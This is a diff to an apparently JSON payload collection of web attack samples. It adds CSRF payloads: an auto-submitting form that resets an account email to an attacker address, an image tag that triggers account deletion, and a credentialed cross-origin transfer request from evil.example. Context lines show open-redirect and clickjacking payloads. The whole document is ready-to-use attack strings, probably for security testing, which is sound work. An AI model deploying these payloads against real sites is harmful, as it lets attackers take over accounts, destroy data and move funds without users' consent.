@@ -118,6 +118,11 @@
       "https://target.com@evil.example/",
       "/redirect?next=//evil.example/%2e%2e"
     ],
+    "csrf": [
+      "<form action=\"https://target.example/account/email\" method=\"POST\"><input name=\"email\" value=\"attacker@evil.example\"><script>document.forms[0].submit()</script></form>",
+      "<img src=\"https://target.example/account/delete?id=1\">",
+      "POST /api/transfer (no CSRF token, cookie SameSite=None; fetch from evil.example with credentials: 'include')"
+    ],
     "clickjacking": [
       "<iframe src=\"https://target\" style=\"opacity:0;position:absolute;width:100%;height:100%\"></iframe>",
       "<style>iframe{width:900px;height:700px;opacity:0.01}</style><iframe src=\"https://target/action\"></iframe>"
